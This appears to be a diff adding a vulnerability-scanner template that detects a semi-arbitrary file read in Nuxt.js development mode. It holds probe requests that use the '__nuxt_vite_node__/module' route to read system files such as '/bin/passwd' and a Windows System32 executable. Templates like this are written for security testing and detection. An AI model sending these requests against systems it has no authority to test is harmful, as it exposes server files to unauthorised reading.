@@ -1,0 +1,28 @@
+id: nuxt-js-semi-lfi
+info:
+  name: Semi Arbitrary File Read in Dev Mode - Nuxt.js
+  severity: medium
+  tags:
+  - huntr
+  - lfi
+  - nuxtjs
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/__nuxt_vite_node__/module//bin/passwd'
+  - '{{BaseURL}}/__nuxt_vite_node__/module/C:/Windows/System32/calc.exe'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"plugin":'
+    - '"pluginCode":'
+    - '"id":'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
